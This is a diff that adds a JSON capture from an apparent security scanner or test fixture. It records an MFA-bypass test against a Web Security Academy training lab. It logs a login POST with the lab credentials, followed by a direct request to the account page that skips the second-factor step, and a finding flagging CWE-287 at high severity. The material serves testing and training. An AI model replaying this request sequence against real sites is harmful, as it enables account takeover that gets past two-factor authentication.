@@ -1,0 +1,164 @@
+{
+ "key": "mfa-simple-bypass",
+ "family": "mfa",
+ "captured_at": "2026-12-14T21:14:39+0700",
+ "ca": [
+  {
+   "id": "buoc_mat_khau",
+   "loai": "tx",
+   "mong_doi": [
+    "Session issued before second factor (verify enforcement)"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a3800fa04f178408029a81300df0041.web-security-academy.net/login",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "32",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a3800fa04f178408029a81300df0041.web-security-academy.net"
+      },
+      "body": "username=carlos&password=montoya"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 0,
+      "location": "/login2"
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Session issued before second factor (verify enforcement)",
+     "cwe": "CWE-287",
+     "severity": "low",
+     "confidence": 0.3
+    }
+   ]
+  },
+  {
+   "id": "bo_qua_buoc_ma",
+   "loai": "seq",
+   "mong_doi": [
+    "Session issued before second factor (verify enforcement)"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0a3800fa04f178408029a81300df0041.web-security-academy.net/login",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "32",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0a3800fa04f178408029a81300df0041.web-security-academy.net"
+      },
+      "body": "username=carlos&password=montoya"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 0,
+      "location": "/login2"
+     }
+    },
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a3800fa04f178408029a81300df0041.web-security-academy.net/my-account?id=carlos",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0a3800fa04f178408029a81300df0041.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3445,
+      "location": null
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Session issued before second factor (verify enforcement)",
+     "cwe": "CWE-287",
+     "severity": "high",
+     "confidence": 0.9
+    }
+   ]
+  },
+  {
+   "id": "form_dang_nhap",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a3800fa04f178408029a81300df0041.web-security-academy.net/login",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Host": "0a3800fa04f178408029a81300df0041.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3059,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "trang_chu",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a3800fa04f178408029a81300df0041.web-security-academy.net/",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0a3800fa04f178408029a81300df0041.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 8319,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
